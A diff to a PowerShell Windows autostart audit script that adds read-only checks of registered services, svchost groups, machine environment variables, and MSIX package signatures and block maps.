               'Get-OneLine', 'Get-FileFacts', 'Test-Present', 'Find-OnSearchPath', 'Get-PathWalk', 'Test-InSystemDir', 'Test-AdminOnlyPath', 'Test-StagingText', 'Get-FirstToken',
               'Test-MicrosoftSigner', 'Get-BuiltName', 'Get-CodePointNote', 'Test-AutochkEntry', 'Get-NativeImagePath', 'Get-BootEntryVerdict', 'Get-BootReport', 'Expand-StubText', 'Get-TryPath',
               'Get-SpaceTrimmedPath', 'Resolve-StubProgram', 'Get-ProgramClass', 'Get-ArgTokens', 'Get-UnaccountedArg', 'Get-UnaccountedVendorArg', 'Get-DllSpec', 'Get-StockArgAccount', 'Get-HandedFacts',
-              'Get-PerUserRoots', 'Test-PerUserText', 'Get-StubGrade', 'Get-StubVerdict', 'Get-ActiveSetupReport', 'Get-TokenElevated', 'Test-OwnAppData', 'Get-RunReport', 'Get-NonPlainSwitch', 'Get-StartupReport', 'Get-PercentDecoded')
+              'Get-PerUserRoots', 'Test-PerUserText', 'Get-StubGrade', 'Get-StubVerdict', 'Get-ActiveSetupReport', 'Get-TokenElevated', 'Test-OwnAppData', 'Get-RunReport', 'Get-NonPlainSwitch', 'Get-StartupReport', 'Get-PercentDecoded',
+              'Test-KnownRowPath', 'Get-SvchostGroup', 'Get-ServiceDllGrade', 'Get-ServiceReport', 'Expand-WithTable', 'Get-VarShown', 'Test-SameExpanded', 'Test-SameDll', 'Test-AdminFolder')
     # The doors: functions that touch the registry or the disk. They are
     # handed only what a pure function passed on.
     $live = @('Read-RegValueState', 'Get-RegKeyLastWrite', 'Get-WhenLine', 'Write-WhenCaveat', 'Write-Marker', 'Get-OpenPath', 'Get-LogicalPath', 'Get-LongPath',
               'Get-ReparseTag', 'Get-DriveKind', 'Read-ImageFacts', 'Get-ImageFacts', 'Read-ActiveSetupRoot', 'Get-SearchDirs', 'Get-KeyWhen', 'Read-RunValues',
-              'Read-ShortcutLink', 'Read-UrlFile', 'Read-StartupItems', 'Read-ShellFolderValue', 'Invoke-NativeStartupPart')
+              'Read-ShortcutLink', 'Read-UrlFile', 'Read-StartupItems', 'Read-ShellFolderValue', 'Invoke-NativeStartupPart',
+              'Read-ServiceValue', 'Read-ServiceEntries', 'Read-SvchostGroups', 'Get-MsixKind', 'Get-ServiceImageFacts', 'Open-ServiceKey', 'Read-MachineEnvironment', 'Test-BlockMapFile')
     $okCommands = @('New-Object', 'Where-Object', 'ForEach-Object', 'Select-Object')
     $okNew = @('System.Collections.ArrayList', 'System.Collections.Generic.List[string]', 'System.Collections.Generic.List[object]')
     $okTypes = @('string', 'string[]', 'int', 'bool', 'char', 'uint32', 'regex', 'Math', 'Array', 'StringComparison', 'StringComparer', 'Environment', 'hashtable', 'scriptblock', 'object[]', 'void')
@@ -3993,7 +5091,7 @@ if ($SelfTest) {
     $stale = @(($pure + $live) | Where-Object { -not ($topNames -ccontains $_) })
     $both = @($pure | Where-Object { $live -ccontains $_ })
     $twice = @($topNames | Group-Object | Where-Object { $_.Count -gt 1 } | ForEach-Object { $_.Name })
-    T 'every function of this tool is on exactly one list: pure (judges text, touches nothing) or a door (touches the registry or the disk)' ($selfIf.Count -eq 1 -and @($perr).Count -eq 0 -and $unlisted.Count -eq 0 -and $stale.Count -eq 0 -and $both.Count -eq 0 -and $twice.Count -eq 0 -and $pure.Count -eq 57) ("unlisted: " + ($unlisted -join ',') + " | listed but not defined: " + ($stale -join ',') + " | on both: " + ($both -join ',') + " | defined twice: " + ($twice -join ','))
+    T 'every function of this tool is on exactly one list: pure (judges text, touches nothing) or a door (touches the registry or the disk)' ($selfIf.Count -eq 1 -and @($perr).Count -eq 0 -and $unlisted.Count -eq 0 -and $stale.Count -eq 0 -and $both.Count -eq 0 -and $twice.Count -eq 0 -and $pure.Count -eq 66) ("unlisted: " + ($unlisted -join ',') + " | listed but not defined: " + ($stale -join ',') + " | on both: " + ($both -join ',') + " | defined twice: " + ($twice -join ','))
     # A pure function defined before the self-test block and a door defined
     # after it, except the pinned registry helpers the report needs.
     $misplaced = @($topFns | Where-Object { ($pure -ccontains $_.Name) -and $_.Extent.StartOffset -gt $selfStart } | ForEach-Object { $_.Name })
@@ -4118,10 +5216,12 @@ if ($SelfTest) {
         if (-not $callers.ContainsKey($cn)) { $callers[$cn] = New-Object System.Collections.Generic.List[string] }
         if (-not $callers[$cn].Contains($z)) { $callers[$cn].Add($z) }
     }
-    $pins = @{ 'Read-ImageFacts' = @('Get-ImageFacts'); 'Get-ImageFacts' = @('(main)'); 'Get-LongPath' = @('Read-ImageFacts'); 'Get-ReparseTag' = @('(main)')
+    $pins = @{ 'Read-ImageFacts' = @('Get-ImageFacts'); 'Get-ImageFacts' = @('(main)', 'Get-ServiceImageFacts'); 'Get-LongPath' = @('Read-ImageFacts'); 'Get-ReparseTag' = @('(main)')
                'Get-RegKeyLastWrite' = @('Get-WhenLine'); 'Get-WhenLine' = @('Get-KeyWhen', '(main)'); 'Get-KeyWhen' = @('(main)')
                'Read-RegValueState' = @('(main)'); 'Read-ActiveSetupRoot' = @('(main)'); 'Get-DriveKind' = @('(main)'); 'Get-SearchDirs' = @('(main)'); 'Read-RunValues' = @('(main)')
-               'Read-StartupItems' = @('(main)'); 'Read-ShortcutLink' = @('Read-StartupItems'); 'Read-UrlFile' = @('Read-StartupItems'); 'Read-ShellFolderValue' = @('(main)'); 'Invoke-NativeStartupPart' = @('(main)') }
+               'Read-StartupItems' = @('(main)'); 'Read-ShortcutLink' = @('Read-StartupItems'); 'Read-UrlFile' = @('Read-StartupItems'); 'Read-ShellFolderValue' = @('(main)'); 'Invoke-NativeStartupPart' = @('(main)')
+               'Read-ServiceEntries' = @('(main)'); 'Read-ServiceValue' = @('Read-ServiceEntries'); 'Read-SvchostGroups' = @('(main)'); 'Get-ServiceImageFacts' = @('(main)'); 'Get-MsixKind' = @('Get-ServiceImageFacts')
+               'Open-ServiceKey' = @('Read-ServiceEntries', 'Read-SvchostGroups'); 'Read-MachineEnvironment' = @('(main)'); 'Test-BlockMapFile' = @('Get-ServiceImageFacts') }
     $pinFault = New-Object System.Collections.Generic.List[string]
     foreach ($k in @($pins.Keys)) {
         $have = @(); if ($callers.ContainsKey($k)) { $have = @($callers[$k].ToArray()) }
@@ -4132,7 +5232,8 @@ if ($SelfTest) {
     # a file command there has to change this list.
     $okMain = @('Read-RegValueState', 'Get-BootReport', 'Write-WhenCaveat', 'Get-WhenLine', 'Get-KeyWhen', 'Get-CleanText', 'Get-OpenPath', 'Write-Marker', 'Read-ActiveSetupRoot', 'Get-ActiveSetupReport',
                 'Select-Object', 'Join-WinPath', 'Get-SearchDirs', 'Get-FileFacts', 'Get-ImageFacts', 'Get-DriveKind', 'New-Object', 'Get-NormalWinPath', 'Test-InList', 'Test-Same', 'Get-OneLine',
-                'Get-ReparseTag', 'Test-Present', 'Get-AsciiFold', 'Where-Object', 'Get-TokenElevated', 'Read-RunValues', 'Get-RunReport', 'Read-StartupItems', 'Get-StartupReport', 'Read-ShellFolderValue', 'Invoke-NativeStartupPart')
+                'Get-ReparseTag', 'Test-Present', 'Get-AsciiFold', 'Where-Object', 'Get-TokenElevated', 'Read-RunValues', 'Get-RunReport', 'Read-StartupItems', 'Get-StartupReport', 'Read-ShellFolderValue', 'Invoke-NativeStartupPart',
+                'Read-ServiceEntries', 'Read-SvchostGroups', 'Get-ServiceImageFacts', 'Get-ServiceReport', 'Read-MachineEnvironment', 'Get-KeyWhen', 'Expand-WithTable')
     $mainBad = @($callers.Keys | Where-Object { $callers[$_].Contains('(main)') -and -not ($okMain -ccontains $_) })
     T 'the doors are opened from named places only: the file reader from the cached probe, the probe from the live half, and the live half runs no command that is not on its list' ($pinFault.Count -eq 0 -and $mainBad.Count -eq 0) ((@($pinFault.ToArray()) + @($mainBad | ForEach-Object { "main runs $_" })) -join ' | ')
 
@@ -4343,7 +5444,13 @@ function Read-ImageFacts {
     } catch { $orig = ''; $product = '' }
     $os = $false
     try { $os = [bool]$sig.IsOSBinary } catch { $os = $false }
-    return @{ State = 'signed'; CN = $cn; RealPath = $real; OriginalName = $orig; ProductName = $product; OsBinary = $os }
+    # When the signing certificate ends, and whether a timestamp vouches that
+    # the file was signed before then (the services part grades the two).
+    $notAfter = $null
+    try { $notAfter = [datetime]$sig.SignerCertificate.NotAfter } catch { $notAfter = $null }
+    $stamped = $false
+    try { $stamped = ($null -ne $sig.TimeStamperCertificate) } catch { $stamped = $false }
+    return @{ State = 'signed'; CN = $cn; RealPath = $real; OriginalName = $orig; ProductName = $product; OsBinary = $os; NotAfter = $notAfter; Stamped = $stamped }
 }
 
 # One answer per path, and a ceiling on how many files are looked at: past
@@ -4448,8 +5555,13 @@ $script:MaxPathDirs = 200
 # the folder a command starts in is already outside what this check sees.
 $script:pathOdd = New-Object System.Collections.Generic.List[string]
 function Get-SearchDirs {
+    # (-Part Service passes the machine's PATH and Windows folder: a service
+    # finds a program named without its folder there, not on this account's.)
+    param([string]$PathText = [string]$env:PATH, [string]$Root = [string]$env:SystemRoot)
     $dirs = New-Object System.Collections.Generic.List[string]
-    foreach ($d in @($script:sys32Dir, (Join-WinPath ([string]$env:SystemRoot) 'System'), [string]$env:SystemRoot) + @(([string]$env:PATH) -csplit ';')) {
+    $s32 = $script:sys32Dir
+    if ($PSBoundParameters.ContainsKey('Root')) { $s32 = Join-WinPath $Root 'System32' }
+    foreach ($d in @($s32, (Join-WinPath $Root 'System'), $Root) + @($PathText -csplit ';')) {
         $x = ([string]$d).Trim(' ', "`t").Trim('"').Trim(' ', "`t")
         if ($x.Length -eq 0) { continue }
         # A drive path or a network path can be placed (the second is never
@@ -4659,6 +5771,379 @@ function Read-ShellFolderValue {
     finally { if ($k) { $k.Close() } }
 }
 
+# ---- services (-Part Service): the live readers --------------------------
+# Every key under HKLM\SYSTEM\CurrentControlSet\Services, through the 64-bit
+# view, as stored: Type, Start, the raw ImagePath with its kind, and the
+# ServiceDll a service host loads (under Parameters first, then on the key
+# itself -- measured: DoSvc keeps it on the key). A key this token may not
+# open is 'denied' (a standard-user token can explain that) or 'unreadable';
+# one that vanished between the listing and the open is skipped. No more
+# keys are opened than any Windows holds; the rest is counted.
+$script:MaxServiceKeys = 8192
+function Read-ServiceValue {
+    param($Key, [string]$Name)
+    $has = $false
+    foreach ($vn in @($Key.GetValueNames())) { if ([string]::Equals([string]$vn, $Name, [StringComparison]::OrdinalIgnoreCase)) { $has = $true } }
+    if (-not $has) { return @{ Kind = ''; Text = ''; Num = -1 } }
+    $kind = [string]$Key.GetValueKind($Name)
+    if ($kind -ceq 'DWord') { return @{ Kind = $kind; Text = ''; Num = [int]$Key.GetValue($Name) } }
+    if ($kind -ceq 'String' -or $kind -ceq 'ExpandString') { return @{ Kind = $kind; Text = [string]$Key.GetValue($Name, '', [Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames); Num = -1 } }
+    return @{ Kind = $kind; Text = ''; Num = -1 }
+}
+# A key named HKLM:\<path> or HKCU:\<path>, opened read-only through the
+# 64-bit view (HKCU has no other).
+function Open-ServiceKey {
+    param([string]$Spec)
+    $hive = [Microsoft.Win32.RegistryHive]::LocalMachine
+    if ($Spec -cmatch '^HKCU:\\') { $hive = [Microsoft.Win32.RegistryHive]::CurrentUser }
+    $rel = $Spec -creplace '^HK(LM|CU):\\', ''
+    $view = if ([Environment]::Is64BitOperatingSystem) { [Microsoft.Win32.RegistryView]::Registry64 } else { [Microsoft.Win32.RegistryView]::Default }
+    $base = [Microsoft.Win32.RegistryKey]::OpenBaseKey($hive, $view)
+    try { return @{ Base = $base; Key = $base.OpenSubKey($rel, $false) } } catch { $base.Close(); throw }
+}
+function Read-ServiceEntries {
+    param([string]$Spec = 'HKLM:\SYSTEM\CurrentControlSet\Services')
+    $out = @{ State = 'ok'; Error = ''; Entries = @(); More = 0 }
+    $base = $null; $k = $null
+    try {
+        try {
+            $ok = Open-ServiceKey $Spec
+            $base = $ok.Base; $k = $ok.Key
+        } catch { $out.State = 'unreadable'; $out.Error = ($_.Exception.GetType().Name + ': ' + $_.Exception.Message); return $out }
+        if ($null -eq $k) { $out.State = 'unreadable'; $out.Error = 'the Services key is not there'; return $out }
+        $names = @()
+        try { $names = @($k.GetSubKeyNames()) } catch { $out.State = 'unreadable'; $out.Error = ($_.Exception.GetType().Name + ': ' + $_.Exception.Message); return $out }
+        $ents = New-Object System.Collections.Generic.List[object]
+        $opened = 0
+        foreach ($n in $names) {
+            if ($opened -ge $script:MaxServiceKeys) { $out.More = $names.Count - $opened; break }
+            $opened++
+            $sk = $null; $pk = $null
+            try {
+                $sk = $k.OpenSubKey($n, $false)
+                if ($null -eq $sk) { continue }
+                $ty = Read-ServiceValue $sk 'Type'
+                $sa = Read-ServiceValue $sk 'Start'
+                $im = Read-ServiceValue $sk 'ImagePath'
+                $dl = @{ Kind = ''; Text = ''; Num = -1 }
+                $pk = $sk.OpenSubKey('Parameters', $false)
+                if ($null -ne $pk) { $dl = Read-ServiceValue $pk 'ServiceDll' }
+                $dk2 = Read-ServiceValue $sk 'ServiceDll'
+                $dllKey = ''; $dllKeyKind = ''
+                if (([string]$dl.Kind).Length -eq 0) { $dl = $dk2 }
+                elseif (([string]$dk2.Kind).Length -gt 0) { $dllKey = [string]$dk2.Text; $dllKeyKind = [string]$dk2.Kind }
+                $ents.Add(@{ Name = [string]$n; State = 'ok'; Error = ''; Type = [int]$ty.Num; TypeKind = [string]$ty.Kind; Start = [int]$sa.Num; Image = [string]$im.Text; ImageKind = [string]$im.Kind; Dll = [string]$dl.Text; DllKind = [string]$dl.Kind; DllKey = $dllKey; DllKeyKind = $dllKeyKind })
+            } catch {
+                $st = 'unreadable'
+                if ($_.Exception -is [System.Security.SecurityException] -or $_.Exception -is [System.UnauthorizedAccessException]) { $st = 'denied' }
+                $ents.Add(@{ Name = [string]$n; State = $st; Error = ($_.Exception.GetType().Name + ': ' + (Get-OneLine $_.Exception.Message)); Type = -1; TypeKind = ''; Start = -1; Image = ''; ImageKind = ''; Dll = ''; DllKind = '' })
+            } finally {
+                if ($pk) { $pk.Close() }
+                if ($sk) { $sk.Close() }
+            }
+        }
+        $out.Entries = @($ents.ToArray())
+        return $out
+    } finally {
+        if ($k) { try { $k.Close() } catch {} }
+        if ($base) { try { $base.Close() } catch {} }
+    }
+}
+# The svchost groups (HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\
+# Svchost): each REG_MULTI_SZ value names a group and lists its services,
+# A-Z folded. $null when the key could not be read.
+function Read-SvchostGroups {
+    param([string]$Spec = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Svchost')
+    $base = $null; $k = $null
+    try {
+        $ok = Open-ServiceKey $Spec
+        $base = $ok.Base; $k = $ok.Key
+        if ($null -eq $k) { return $null }
+        $g = @{}
+        foreach ($vn in @($k.GetValueNames())) {
+            if ([string]$k.GetValueKind($vn) -cne 'MultiString') { continue }
+            $g[(Get-AsciiFold ([string]$vn))] = @(foreach ($m in @($k.GetValue($vn))) { Get-AsciiFold ([string]$m) })
+        }
+        return $g
+    } catch { return $null }
+    finally {
+        if ($k) { try { $k.Close() } catch {} }
+        if ($base) { try { $base.Close() } catch {} }
+    }
+}
+# The environment Windows' service manager fills %variables% in from: the
+# machine's (Session Manager\Environment), plus what Windows sets for every
+# process -- the Windows folder and its drive, Program Files and the common
+# files folders, ProgramData and Public -- each read from where Windows keeps
+# it, never from this process's environment, which a user's own variables
+# override. Values are filled in from one another (Path=%SystemRoot%\...).
+# Keys are names, A-Z folded.
+function Read-MachineEnvironment {
+    $env0 = @{}
+    $winDir0 = ''
+    try { $winDir0 = [string][Environment]::GetFolderPath('Windows') } catch { $winDir0 = '' }
+    $from = @{}
+    $conflicts = New-Object System.Collections.Generic.List[string]
+    $base = $null
+    try {
+        $view = if ([Environment]::Is64BitOperatingSystem) { [Microsoft.Win32.RegistryView]::Registry64 } else { [Microsoft.Win32.RegistryView]::Default }
+        $base = [Microsoft.Win32.RegistryKey]::OpenBaseKey([Microsoft.Win32.RegistryHive]::LocalMachine, $view)
+        foreach ($spec in @(@('SYSTEM\CurrentControlSet\Control\Session Manager\Environment', $null),
+                            @('SOFTWARE\Microsoft\Windows\CurrentVersion', @(@('ProgramFilesDir', 'programfiles'), @('ProgramFilesDir', 'programw6432'), @('ProgramFilesDir (x86)', 'programfiles(x86)'),
+                                @('CommonFilesDir', 'commonprogramfiles'), @('CommonFilesDir', 'commonprogramw6432'), @('CommonFilesDir (x86)', 'commonprogramfiles(x86)'),
+                                @('ProgramFilesDir (Arm)', 'programfiles(arm)'), @('CommonFilesDir (Arm)', 'commonprogramfiles(arm)'))),
+                            @('SOFTWARE\Microsoft\Windows NT\CurrentVersion\ProfileList', @(@('ProgramData', 'programdata'), @('ProgramData', 'allusersprofile'), @('Public', 'public'))))) {
+            $k = $null
+            try {
+                $k = $base.OpenSubKey([string]$spec[0], $false)
+                if ($null -eq $k) { continue }
+                if ($null -eq $spec[1]) {
+                    foreach ($vn in @($k.GetValueNames())) {
+                        $vk = [string]$k.GetValueKind($vn)
+                        if ($vk -ceq 'String' -or $vk -ceq 'ExpandString') { $env0[(Get-AsciiFold ([string]$vn))] = [string]$k.GetValue($vn, '', [Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames) }
+                    }
+                } else {
+                    foreach ($pair in $spec[1]) {
+                        $v = $k.GetValue([string]$pair[0], $null, [Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames)
+                        if ($null -eq $v -or ([string]$v).Length -eq 0) { continue }
+                        $nm = [string]$pair[1]
+                        # Two sources for one name, saying different things:
+                        # which one the service manager uses is not measured.
+                        if ($env0.ContainsKey($nm) -and -not (Test-SameExpanded ([string]$env0[$nm]) ([string]$v) @{ systemdrive = $winDir0.Substring(0, [Math]::Min(2, $winDir0.Length)); systemroot = $winDir0; windir = $winDir0 })) { $conflicts.Add($nm) }
+                        else { $env0[$nm] = [string]$v }
+                    }
+                }
+            } catch { continue }
+            finally { if ($k) { $k.Close() } }
+        }
+    } catch {}
+    finally { if ($base) { try { $base.Close() } catch {} } }
+    # The Windows folder from Windows itself (GetWindowsDirectory: the folder
+    # it booted), never from the registry's SystemRoot value, which an
+    # administrator can rewrite to send every "Windows folder" test elsewhere.
+    # A registry value that disagrees is said.
+    $winDir = ''
+    try { $winDir = [string][Environment]::GetFolderPath('Windows') } catch { $winDir = '' }
+    $regRoot = ''
+    try {
+        $k2 = $base2 = $null
+        $view2 = if ([Environment]::Is64BitOperatingSystem) { [Microsoft.Win32.RegistryView]::Registry64 } else { [Microsoft.Win32.RegistryView]::Default }
+        $base2 = [Microsoft.Win32.RegistryKey]::OpenBaseKey([Microsoft.Win32.RegistryHive]::LocalMachine, $view2)
+        $k2 = $base2.OpenSubKey('SOFTWARE\Microsoft\Windows NT\CurrentVersion', $false)
+        if ($k2) { $regRoot = [string]$k2.GetValue('SystemRoot', '') }
+    } catch { $regRoot = '' }
+    finally { if ($k2) { $k2.Close() }; if ($base2) { $base2.Close() } }
+    if ($regRoot.Length -gt 0 -and $winDir.Length -gt 0 -and -not [string]::Equals($regRoot.TrimEnd('\'), $winDir.TrimEnd('\'), [StringComparison]::OrdinalIgnoreCase)) { $conflicts.Add('SystemRoot (the registry says ' + $regRoot + ', Windows booted from ' + $winDir + ')') }
+    foreach ($nm in @('systemroot', 'windir')) {
+        if ($env0.ContainsKey($nm) -and $winDir.Length -gt 0 -and -not (Test-SameExpanded ([string]$env0[$nm]) $winDir @{ systemroot = $winDir })) { $conflicts.Add($nm) }
+    }
+    if ($winDir.Length -ge 3) {
+        $env0['systemroot'] = $winDir
+        $env0['windir'] = $winDir
+        $env0['systemdrive'] = $winDir.Substring(0, 2)
+    }
+    for ($round = 0; $round -lt 4; $round++) {
+        foreach ($kk in @($env0.Keys)) { $env0[$kk] = [string](Expand-WithTable ([string]$env0[$kk]) $env0).Text }
+    }
+    # A name two sources disagree on is left out: a service that uses it is
+    # then named ("a variable the machine does not define"), never graded
+    # with a guess.
+    foreach ($c in @($conflicts.ToArray())) { $ck = ([string]$c -split ' ')[0].ToLowerInvariant(); if ($ck -ne 'systemroot' -and $ck -ne 'windir') { [void]$env0.Remove($ck) } }
+    return @{ Vars = $env0; Conflicts = @($conflicts.ToArray()) }
+}
+# Does a package's own block map vouch for this file? AppxBlockMap.xml lists
+# each file of the package with its size and the SHA-256 of every 64 KB
+# block (Microsoft, "Package block map schema"); Windows checks a package's
+# files against it. The package's signature says nothing about a file put in
+# its folder afterwards, so a file is the package's only when every block
+# matches. The XML is read with no DTD and no resolver: reading it must never
+# reach the network. Paths are passed openable (Get-OpenPath).
+# Returns match | nomatch | notlisted | unread | nosig (the block map is
+# not the one the package's signature vouches for).
+$script:MaxBlockMapBytes = 268435456
+function Test-BlockMapFile {
+    param([string]$BlockMap, [string]$Rel, [string]$File, [string]$Signature = '', [string]$Publisher = '')
+    $doc = New-Object System.Xml.XmlDocument
+    try {
+        $set = New-Object System.Xml.XmlReaderSettings
+        $set.DtdProcessing = [System.Xml.DtdProcessing]::Prohibit
+        $set.XmlResolver = $null
+        $doc.XmlResolver = $null
+        $rd = [System.Xml.XmlReader]::Create($BlockMap, $set)
+        try { $doc.Load($rd) } finally { $rd.Close() }
+    } catch { return 'unread' }
+    # The package's hash, named by the block map (SHA-256, -384 or -512).
+    $hm = [string]$doc.DocumentElement.GetAttribute('HashMethod')
+    $alg = ''; $hlen = 0
+    if ($hm -ceq 'http://www.w3.org/2001/04/xmlenc#sha256') { $alg = 'SHA256'; $hlen = 32 }
+    elseif ($hm -ceq 'http://www.w3.org/2001/04/xmldsig-more#sha384') { $alg = 'SHA384'; $hlen = 48 }
+    elseif ($hm -ceq 'http://www.w3.org/2001/04/xmlenc#sha512') { $alg = 'SHA512'; $hlen = 64 }
+    else { return 'unread' }
+    # The block map is itself vouched for by the package's signature file:
+    # AppxSignature.p7x (a 'PKCX' header, then PKCS #7) signs content that
+    # begins 'APPX' and then holds 4-byte tags each followed by a digest
+    # (AXPC, AXCD, AXCT, AXBM, AXCI); AXBM's is the block map's. Checked
+    # offline: the signature over that content, and the signer's name
+    # against the package's publisher, compared as names. NOT checked: the
+    # signer certificate's chain -- building one can reach the network,
+    # which this audit never does (see THREAT_MODEL). Skipped only when no
+    # signature path is given (CI's reader test of a copied map).
+    if ($Signature.Length -gt 0) {
+        try {
+            Add-Type -AssemblyName System.Security -ErrorAction SilentlyContinue
+            $sb = [IO.File]::ReadAllBytes($Signature)
+            if ($sb.Length -lt 8 -or [Text.Encoding]::ASCII.GetString($sb, 0, 4) -cne 'PKCX') { return 'nosig' }
+            $body = New-Object byte[] ($sb.Length - 4)
+            [Array]::Copy($sb, 4, $body, 0, $body.Length)
+            $cms = New-Object System.Security.Cryptography.Pkcs.SignedCms
+            $cms.Decode($body)
+            $cms.CheckSignature($true)
+            $cert = $cms.SignerInfos[0].Certificate
+            if ($null -eq $cert) { return 'nosig' }
+            $same = [string]::Equals([string]$cert.Subject, $Publisher, [StringComparison]::Ordinal)
+            if (-not $same) {
+                try { $same = [string]::Equals((New-Object System.Security.Cryptography.X509Certificates.X500DistinguishedName($Publisher)).Format($false), $cert.SubjectName.Format($false), [StringComparison]::Ordinal) } catch { $same = $false }
+            }
+            if (-not $same) { return 'nosig' }
+            $ct = $cms.ContentInfo.Content
+            $magic = -1
+            for ($i = 0; $i -le $ct.Length - 4; $i++) { if ($ct[$i] -eq 0x41 -and $ct[$i + 1] -eq 0x50 -and $ct[$i + 2] -eq 0x50 -and $ct[$i + 3] -eq 0x58) { $magic = $i; break } }
+            if ($magic -lt 0) { return 'nosig' }
+            $at = -1; $pos = $magic + 4
+            while ($pos + 4 + $hlen -le $ct.Length) {
+                $t = [Text.Encoding]::ASCII.GetString($ct, $pos, 4)
+                if ($t -cnotmatch '^AX[A-Z]{2}\z') { break }
+                if ($t -ceq 'AXBM') { $at = $pos + 4; break }
+                $pos += 4 + $hlen
+            }
+            if ($at -lt 0) { return 'nosig' }
+            $hasher = [System.Security.Cryptography.HashAlgorithm]::Create($alg)
+            try { $hb = $hasher.ComputeHash([IO.File]::ReadAllBytes($BlockMap)) } finally { $hasher.Dispose() }
+            for ($i = 0; $i -lt $hlen; $i++) { if ($hb[$i] -ne $ct[$at + $i]) { return 'nosig' } }
+        } catch { return 'nosig' }
+    }
+    $node = $null
+    foreach ($fe in @($doc.DocumentElement.ChildNodes)) {
+        if ($fe.NodeType -ne [System.Xml.XmlNodeType]::Element -or $fe.LocalName -cne 'File') { continue }
+        if ([string]::Equals([string]$fe.GetAttribute('Name'), $Rel, [StringComparison]::OrdinalIgnoreCase)) { $node = $fe; break }
+    }
+    if ($null -eq $node) { return 'notlisted' }
+    $size = [long]-1
+    if (-not [long]::TryParse([string]$node.GetAttribute('Size'), [ref]$size) -or $size -lt 0 -or $size -gt $script:MaxBlockMapBytes) { return 'unread' }
+    $fs = $null; $sha = $null
+    try {
+        $fs = [IO.File]::Open($File, [IO.FileMode]::Open, [IO.FileAccess]::Read, [IO.FileShare]::Read)
+        if ([long]$fs.Length -ne $size) { return 'nomatch' }
+        $sha = [System.Security.Cryptography.HashAlgorithm]::Create($alg)
+        $buf = New-Object byte[] 65536
+        foreach ($b in @($node.ChildNodes)) {
+            if ($b.NodeType -ne [System.Xml.XmlNodeType]::Element -or $b.LocalName -cne 'Block') { continue }
+            $got = 0
+            while ($got -lt 65536) { $r = $fs.Read($buf, $got, 65536 - $got); if ($r -le 0) { break }; $got += $r }
+            if ($got -eq 0) { return 'nomatch' }
+            if (-not [string]::Equals([Convert]::ToBase64String($sha.ComputeHash($buf, 0, $got)), [string]$b.GetAttribute('Hash'), [StringComparison]::Ordinal)) { return 'nomatch' }
+        }
+        if ($fs.Position -ne $fs.Length) { return 'nomatch' }
+        return 'match'
+    } catch { return 'unread' }
+    finally {
+        if ($fs) { $fs.Dispose() }
+        if ($sha) { $sha.Dispose() }
+    }
+}
+# The MSIX package a service program lives in: Windows signs the package,
+# not each file inside it, so the file itself reads NotSigned (a field false
+# positive, 2026-09-06: Intel's graphics service). Microsoft: "Any value other
+# than None indicates that the package is signed with a trusted certificate,
+# since it is not possible to install a package that is signed with an
+# untrusted or otherwise invalid certificate." Asked once for every package
+# (-AllUsers needs an administrator; the per-user list is the fallback).
+$script:appxKinds = $null
+function Get-MsixKind {
+    param([string]$Full)
+    if ($null -eq $script:appxKinds) {
+        $script:appxKinds = New-Object 'System.Collections.Generic.Dictionary[string,string]' ([StringComparer]::Ordinal)
+        $pk = @()
+        try { $pk = @(Get-AppxPackage -AllUsers -ErrorAction Stop) } catch { try { $pk = @(Get-AppxPackage -ErrorAction Stop) } catch { $pk = @() } }
+        foreach ($a in $pk) { if ($a -and $a.PackageFullName) { $script:appxKinds[[string]$a.PackageFullName] = ([string]$a.SignatureKind + '|' + [string]$a.Publisher) } }
+    }
+    if ($script:appxKinds.ContainsKey($Full)) {
+        $v = [string]$script:appxKinds[$Full]; $bar = $v.IndexOf('|')
+        return @{ Resolved = $true; Kind = $v.Substring(0, $bar); Publisher = $v.Substring($bar + 1) }
+    }
+    return @{ Resolved = $false; Kind = ''; Publisher = '' }
+}
+# The facts a service's program is graded on: the shared reader's, and two
+# rules carried over from the old service check. (1) A certificate past its
+# end date with no timestamp is not a valid signature. (Revocation is what
+# Windows' own signature answer already says: a certificate it distrusts is
+# not 'Valid'. A check that asks the issuer would make a network connection,
+# which -readonly promises this audit never does.) (2) A NotSigned program
+# inside %ProgramFiles%\WindowsApps is graded by its package: Store or System
+# is a signed vendor; Developer, Enterprise and None are named; a package
+# that cannot be looked up is named, or, on a standard-user token, deferred.
+$script:svcFacts = New-Object 'System.Collections.Generic.Dictionary[string,object]' ([StringComparer]::Ordinal)
+function Get-ServiceImageFacts {
+    param([string]$Path)
+    if ($script:svcFacts.ContainsKey($Path)) { return $script:svcFacts[$Path] }
+    $f0 = Get-ImageFacts $Path
+    $f = @{}
+    if ($f0 -is [hashtable]) { foreach ($kk in @($f0.Keys)) { $f[$kk] = $f0[$kk] } }
+    $real = [string]$f.RealPath
+    if ($real.Length -eq 0) { $real = $Path }
+    if ([string]$f.State -ceq 'signed' -and $f.NotAfter -is [datetime] -and $f.NotAfter -lt (Get-Date) -and -not [bool]$f.Stamped) {
+        $f.State = 'unsigned'
+        $f.Status = "its signing certificate ended on $($f.NotAfter.ToString('yyyy-MM-dd')) and the signature carries no timestamp"
+    }
+    $pf = ''
+    if ($script:machineEnv -is [hashtable]) { $pf = [string]$script:machineEnv['programfiles'] }
+    if ($pf.Length -eq 0) { $pf = [string]$env:ProgramW6432 }
+    if ($pf.Length -eq 0) { $pf = [string]$env:ProgramFiles }
+    $apps = Get-AsciiFold ((Get-NormalWinPath (Join-WinPath $pf 'WindowsApps')) + '\')
+    if ([string]$f.State -ceq 'unsigned' -and [string]$f.Status -ceq 'NotSigned' -and $pf.Length -gt 0 -and (Test-Starts (Get-AsciiFold (Get-NormalWinPath $real)) $apps)) {
+        $after = (Get-NormalWinPath $real).Substring($apps.Length)
+        $cut = Get-IndexOf $after '\'
+        if ($cut -gt 0) {
+            $full = $after.Substring(0, $cut)
+            $mk = Get-MsixKind $full
+            if ($mk.Resolved -and ($mk.Kind -ceq 'Store' -or $mk.Kind -ceq 'System')) {
+                # The package's signature covers its own files only: this one
+                # must be on its block map, every block matching.
+                $root = (Get-NormalWinPath $real).Substring(0, $apps.Length + $cut)
+                # Both files through the door first: a link there could lead
+                # to a server, and reading it would connect to that server.
+                $bmPath = Join-WinPath $root 'AppxBlockMap.xml'; $sgPath = Join-WinPath $root 'AppxSignature.p7x'
+                $bmv = 'unread'
